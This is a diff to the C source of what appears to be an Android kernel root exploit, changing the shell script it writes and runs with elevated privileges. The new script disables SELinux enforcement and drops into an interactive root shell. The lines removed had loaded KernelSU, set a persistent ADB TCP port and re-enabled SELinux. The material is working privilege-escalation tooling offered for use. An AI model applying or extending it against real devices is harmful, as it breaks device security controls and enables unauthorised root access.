@@ -923,44 +923,9 @@ static void write_root_script(void) {
   const char *script =
     "#!/system/bin/sh\n"
     "echo '[+] root shell pid='$$ 'uid='$(id -u)\n"
-    "KSUD=$(find /data/app -path '*/com.resukisu.resukisu*/lib/arm64/libksud.so' 2>/dev/null | head -1)\n"
-    "if [ -z \"$KSUD\" ]; then KSUD=/data/adb/ksu/bin/ksud; fi\n"
-    "if grep -q kernelsu /proc/modules 2>/dev/null; then\n"
-    "  echo '[+] KernelSU already loaded'\n"
-    "elif [ -x \"$KSUD\" ] || [ -f \"$KSUD\" ]; then\n"
-    "  echo '[*] ksud:' $KSUD\n"
-    "  chmod 755 \"$KSUD\" 2>/dev/null\n"
-    "  KVER=$(uname -r | cut -d. -f1-2)\n"
-    "  AVER=$(uname -r | grep -o 'android[0-9]*')\n"
-    "  KMI=\"${AVER}-${KVER}\"\n"
-    "  echo '[*] KMI=' $KMI\n"
-    "  mkdir -p /data/adb/ksu 2>/dev/null\n"
-    "  echo '[*] ksud late-load --kmi' $KMI\n"
-    "  setsid \"$KSUD\" late-load --kmi \"$KMI\" </dev/null >/dev/null 2>&1 &\n"
-    "  KSUD_PID=$!\n"
-    "  echo '[*] ksud pid='$KSUD_PID\n"
-    "  for w in $(seq 1 30); do\n"
-    "    grep -q kernelsu /proc/modules 2>/dev/null && break\n"
-    "    sleep 1\n"
-    "  done\n"
-    "  grep -q kernelsu /proc/modules 2>/dev/null && echo '[+] KSU LOADED' || echo '[!] KSU NOT loaded'\n"
-    "  grep kernelsu /proc/modules && echo '[+] KSU loaded' || echo '[!] KSU NOT loaded'\n"
-    "fi\n"
-    "RSPROP=$(find /data/app -path '*/com.resukisu.resukisu*/lib/arm64/libksud.so' 2>/dev/null | head -1)\n"
-    "if [ -n \"$RSPROP\" ]; then\n"
-    "  chmod 755 \"$RSPROP\" 2>/dev/null\n"
-    "  ADB_PORT=$(cat /data/local/tmp/a/adb_port 2>/dev/null || echo 5555)\n"
-    "  \"$RSPROP\" resetprop -p persist.adb.tcp.port $ADB_PORT 2>&1 && echo \"[+] persist.adb.tcp.port=$ADB_PORT set via resetprop\"\n"
-    "  \"$RSPROP\" resetprop service.adb.tcp.port $ADB_PORT 2>/dev/null\n"
-    "fi\n"
-    "rm -f /data/local/tmp/.ghostlock_w1\n"
-    "APK=$(pm path com.resukisu.resukisu 2>/dev/null | sed 's/package://')\n"
-    "if [ -n \"$APK\" ] && [ -x /data/adb/ksud ]; then\n"
-    "  /data/adb/ksud kernel dynamic-manager set-apk \"$APK\" 2>/dev/null && echo '[+] dynamic manager set'\n"
-    "fi\n"
-    "echo 1 > /sys/fs/selinux/enforce 2>/dev/null\n"
-    "echo '[*]' $(id) 'enforce='$(cat /sys/fs/selinux/enforce 2>/dev/null)\n"
-    "echo '[+] done'\n"
+    "id\n"
+    "echo 0 > /sys/fs/selinux/enforce 2>/dev/null\n"
+    "echo '[*] enforce='$(cat /sys/fs/selinux/enforce 2>/dev/null)\n"
     "if [ -t 0 ]; then exec /system/bin/sh -i; fi\n";
   write(sfd, script, strlen(script));
   close(sfd);
@@ -1050,7 +1015,7 @@ static void child_main(struct child_pipes *p) {
     _exit(1);
   }
   if (gc > 0) waitpid(gc, NULL, 0);
-  for (;;) pause();
+  _exit(0);
 }
 
 static pid_t spawn_child(struct child_pipes *p) {
@@ -1200,20 +1165,9 @@ int run_exploit(int argc, char **argv) {
     return 1;
   }
 
-  sleep(2);
   TIMER("exploit complete");
-
-  pr_info("waiting for su...\n");
-  for (int i = 0; i < 60; i++) {
-    if (system("su -c 'id' > /dev/null 2>&1") == 0) {
-      pr_success("su ready, fixing SELinux policy\n");
-      fix_selinux_policy();
-      system("su -c 'setenforce 1' > /dev/null 2>&1");
-      pr_success("sepolicy fix done\n");
-      break;
-    }
-    sleep(1);
-  }
+  pr_info("waiting for root shell to exit...\n");
+  waitpid(child, NULL, 0);
 
   return 0;
 }
